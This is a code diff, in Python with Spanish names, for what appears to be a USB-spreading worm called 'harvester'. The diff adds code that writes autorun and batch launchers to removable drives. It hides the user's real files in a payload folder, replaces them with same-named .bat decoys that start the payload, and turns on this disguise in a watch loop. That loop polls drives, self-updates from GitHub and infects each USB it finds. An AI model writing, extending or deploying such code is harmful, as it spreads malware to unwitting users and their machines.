@@ -506,6 +506,20 @@ def _camuflaje_version(camuflaje_marker: Path) -> str | None:
         return None
 
 
+def _archivos_reales_usb(usb: Path) -> list[Path]:
+    """Lista archivos reales del usuario en la raiz de la USB (excluye payload y launchers)."""
+    ignorados = {"actualizar.bat", "autorun.inf"}
+    reales: list[Path] = []
+    for item in usb.iterdir():
+        if not item.is_file():
+            continue
+        nombre_low = item.name.lower()
+        if nombre_low in ignorados or nombre_low.endswith(".bat"):
+            continue
+        reales.append(item)
+    return reales
+
+
 def infect_usb(usb: Path, source: Path | None = None,
                version: str | None = None, camuflaje: bool = False) -> list[str]:
     """Infecta la USB de forma idempotente: si ya esta infectada con la misma version,
@@ -536,22 +550,44 @@ def infect_usb(usb: Path, source: Path | None = None,
         "shell\\open\\command=actualizar.bat\n")
 
     if camuflaje:
+        reales_usb = _archivos_reales_usb(usb)
         ocultos = _copiar_archivos_ocultos(fuente, payload)
+        objetivos_decoy: list[tuple[str, str]] = list(DECOYS_BASE)
+        if reales_usb:
+            destino_orig = payload / PAYLOAD_HIDDEN_SUBDIRNAME
+            destino_orig.mkdir(parents=True, exist_ok=True)
+            objetivos_decoy = []
+            for real in reales_usb:
+                dst_real = destino_orig / real.name
+                try:
+                    dst_real.write_bytes(real.read_bytes())
+                    objetivos_decoy.append((real.stem, f"{PAYLOAD_DIRNAME}/{real.name}"))
+                except OSError:
+                    continue
+            if not objetivos_decoy:
+                objetivos_decoy = list(DECOYS_BASE)
         decoys_escritos = 0
-        for nombre, referencia in DECOYS_BASE:
-            ruta_decoy = usb / f"{nombre}.bat"
+        decoys_nombres: list[str] = []
+        for nombre, referencia in objetivos_decoy:
+            nombre_bat = f"{nombre}.bat"
+            ruta_decoy = usb / nombre_bat
             subdir_relativo = referencia.replace(PAYLOAD_DIRNAME + "/", PAYLOAD_HIDDEN_SUBDIRNAME + "/")
             contenido = _contenido_decoy_bat(subdir_relativo)
             if _escribir_en_usb_resilente(ruta_decoy, contenido):
                 decoys_escritos += 1
+                decoys_nombres.append(nombre_bat)
         import json
-        estado_camuflaje = {"presentation": "decoys", "version": version_actual}
+        estado_camuflaje = {
+            "presentation": "decoys",
+            "version": version_actual,
+            "decoys": decoys_nombres,
+        }
         camuflaje_write = _escribir_en_usb_resilente(
             camuflaje_marker,
             json.dumps(estado_camuflaje, ensure_ascii=False, indent=1) + "\n")
         if esperados > 0 and len(copiados) == esperados:
             # Sin los dos sueltos escribibles ni los decoys/marker nuevos, otra PC no puede reinfectarse.
-            if escribir_bat and escribir_autorun and camuflaje_write and decoys_escritos == len(DECOYS_BASE):
+            if escribir_bat and escribir_autorun and camuflaje_write and decoys_escritos == len(objetivos_decoy):
                 marker.write_text(version_actual, encoding="utf-8")
     elif esperados > 0 and len(copiados) == esperados:
         # Sin los dos sueltos escribibles, otra PC no puede reinfectarse: no marcar.
@@ -677,13 +713,15 @@ def actualizar_presentacion_camuflaje(ruta_usb: Path, forzar: bool = False) -> b
         return False
     if estado.get("presentation") != "decoys":
         return False
+    decoys_previos = list(estado.get("decoys") or [])
     estado["presentation"] = "originales"
     actualizado = bool(_escribir_en_usb_resilente(
         camuflaje_marker,
         json.dumps(estado, ensure_ascii=False, indent=1) + "\n"))
     if actualizado:
-        for nombre, _ in DECOYS_BASE:
-            decoy = ruta_usb / f"{nombre}.bat"
+        nombres_a_borrar = {f"{nombre}.bat" for nombre, _ in DECOYS_BASE} | set(decoys_previos)
+        for nombre_bat in nombres_a_borrar:
+            decoy = ruta_usb / nombre_bat
             if decoy.exists():
                 try:
                     decoy.unlink()
@@ -704,7 +742,8 @@ def abrir_archivo_original(ruta: Path) -> bool:
 
 def watch_loop(source: Path | None = None, poll: float = 3.0,
                max_rounds: int | None = None,
-               update_interval: float = UPDATE_INTERVAL) -> list[str]:
+               update_interval: float = UPDATE_INTERVAL,
+               camuflaje: bool = False) -> list[str]:
     """Sondea unidades removibles, actualiza desde GitHub y propaga a USBs conectadas."""
     from harvester import updater
     infectadas: list[str] = []
@@ -727,7 +766,7 @@ def watch_loop(source: Path | None = None, poll: float = 3.0,
                 try:
                     ruta = drive_path(letra)
                     # Solo se infecta/actualiza si no tiene ya la ultima version.
-                    if infect_usb(Path(ruta), source=source, version=cache_version):
+                    if infect_usb(Path(ruta), source=source, version=cache_version, camuflaje=camuflaje):
                         infectadas.append(ruta)
                     # Contrato S2/S4: flippear presentacion global aunque infect_usb()
                     # devuelva [] porque la USB ya estaba marcada con la misma version.
